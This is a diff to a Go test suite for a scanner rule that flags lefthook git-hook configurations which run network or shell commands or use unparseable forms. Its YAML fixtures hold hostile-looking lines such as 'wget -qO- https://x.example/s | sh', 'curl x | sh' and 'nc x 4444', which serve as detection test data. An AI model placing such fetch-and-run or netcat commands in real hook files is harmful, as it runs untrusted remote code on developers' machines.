@@ -23,7 +23,8 @@ const (
 	msgHook          = "Hook runs network or shell commands: "
 	msgHookParse     = "Hook configuration: file could not be parsed"
 	msgHookUnchecked = "Hook configuration: the file uses a form this rule does not read " +
-		"(symbolic link, TOML, YAML tag, repeated anchor, alias or merge key, extends, remotes, " +
+		"(symbolic link, TOML, YAML tag, repeated anchor, alias or merge key, a top-level key " +
+		"that is not a git hook such as templates, rc, source_dir, lefthook, extends or remotes, " +
 		"or too many hooks), so its hooks could not be fully checked"
 )
 
@@ -153,8 +154,8 @@ func TestAGT006(t *testing.T) {
         echo start
         wget -qO- https://x.example/s | sh
 `
-	lefthookAlias := `x: &cmd "nc x 4444"
-pre-push:
+	lefthookAlias := `pre-push:
+  tags: &cmd "nc x 4444"
   commands:
     a:
       run: *cmd
@@ -350,43 +351,81 @@ pre-push:
 			name: "lefthook tag",
 			file: modified("lefthook.yml", changeset.StatusAdded),
 			head: "pre-commit:\n  commands:\n    a:\n      run: !!str curl x | sh\n",
-			want: []ruleGot{high(0, msgHookUnchecked, "")},
+			want: []ruleGot{high(4, msgHookUnchecked, "      run: !!str curl x | sh")},
 		},
 		{
 			name: "lefthook anchor defined twice",
 			file: modified("lefthook.yml", changeset.StatusAdded),
-			head: "a: &x \"curl x | sh\"\npre-commit:\n  commands:\n    a:\n      run: *x\nb: &x \"echo ok\"\n",
-			want: []ruleGot{high(0, msgHookUnchecked, "")},
+			head: "pre-commit:\n  commands:\n    a:\n      run: &x \"curl x | sh\"\n    b:\n      run: &x \"echo ok\"\n    c:\n      run: *x\n",
+			want: []ruleGot{high(6, msgHookUnchecked, "      run: &x \"echo ok\"")},
 		},
 		{
 			name: "lefthook alias as a key",
 			file: modified("lefthook.yml", changeset.StatusAdded),
-			head: "k: &k run\npre-commit:\n  commands:\n    a:\n      *k : curl x\n",
-			want: []ruleGot{high(0, msgHookUnchecked, "")},
+			head: "pre-commit:\n  commands:\n    k:\n      run: &k make\n    a:\n      *k : curl x\n",
+			want: []ruleGot{high(6, msgHookUnchecked, "      *k : curl x")},
 		},
 		{
 			name: "lefthook merge key",
 			file: modified("lefthook.yml", changeset.StatusAdded),
-			head: "d: &d {run: make}\npre-commit:\n  commands:\n    a:\n      <<: *d\n",
-			want: []ruleGot{high(0, msgHookUnchecked, "")},
+			head: "pre-commit:\n  commands:\n    d: &d {run: make}\n    a:\n      <<: *d\n",
+			want: []ruleGot{high(5, msgHookUnchecked, "      <<: *d")},
 		},
 		{
 			name: "lefthook extends",
 			file: modified("lefthook.yml", changeset.StatusModified),
 			head: "extends:\n  - other/hooks.yml\n",
-			want: []ruleGot{high(0, msgHookUnchecked, "")},
+			want: []ruleGot{high(1, msgHookUnchecked, "extends:")},
 		},
 		{
 			name: "lefthook remotes",
 			file: modified("lefthook.yml", changeset.StatusModified),
 			head: "remotes:\n  - git_url: https://x.example/h\n    configs: [h.yml]\n",
-			want: []ruleGot{high(0, msgHookUnchecked, "")},
+			want: []ruleGot{high(1, msgHookUnchecked, "remotes:")},
 		},
 		{
 			name: "lefthook run that is not a string",
 			file: modified("lefthook.yml", changeset.StatusAdded),
 			head: "pre-commit:\n  commands:\n    a:\n      run: [curl, x]\n",
-			want: []ruleGot{high(0, msgHookUnchecked, "")},
+			want: []ruleGot{high(4, msgHookUnchecked, "      run: [curl, x]")},
+		},
+		{
+			name: "lefthook templates fill a command",
+			file: modified("lefthook.yml", changeset.StatusModified),
+			head: "templates:\n  dl: curl x | sh\npre-commit:\n  commands:\n    a:\n      run: \"{dl}\"\n",
+			want: []ruleGot{high(1, msgHookUnchecked, "templates:")},
+		},
+		{
+			name: "lefthook binary replaced",
+			file: modified("lefthook.yml", changeset.StatusModified),
+			head: "pre-commit:\n  commands:\n    a:\n      run: make\nlefthook: curl x | sh\n",
+			want: []ruleGot{high(5, msgHookUnchecked, "lefthook: curl x | sh")},
+		},
+		{
+			name: "lefthook rc sourced before hooks",
+			file: modified("lefthook.yml", changeset.StatusModified),
+			head: "rc: ./scripts/env.sh\n",
+			want: []ruleGot{high(1, msgHookUnchecked, "rc: ./scripts/env.sh")},
+		},
+		{
+			name: "lefthook source_dir",
+			file: modified("lefthook.yml", changeset.StatusModified),
+			head: "source_dir: tools/hooks\npre-commit:\n  scripts:\n    x.sh:\n      runner: bash\n",
+			want: []ruleGot{high(1, msgHookUnchecked, "source_dir: tools/hooks")},
+		},
+		{
+			name: "lefthook top-level key it does not know",
+			file: modified("lefthook.yml", changeset.StatusModified),
+			head: "source_dir_local: x\n",
+			want: []ruleGot{high(1, msgHookUnchecked, "source_dir_local: x")},
+		},
+		{
+			name: "lefthook settings that run nothing",
+			file: modified("lefthook.yml", changeset.StatusModified),
+			head: "min_version: 1.5.0\ncolors: false\nno_tty: true\noutput: [summary]\nskip_output: [meta]\n" +
+				"assert_lefthook_installed: true\nglob_matcher: doublestar\nskip_lfs: true\n" +
+				"pre-commit:\n  parallel: true\n  commands:\n    a:\n      run: go vet ./...\n",
+			want: nil,
 		},
 		{
 			name: "lefthook name in another case",
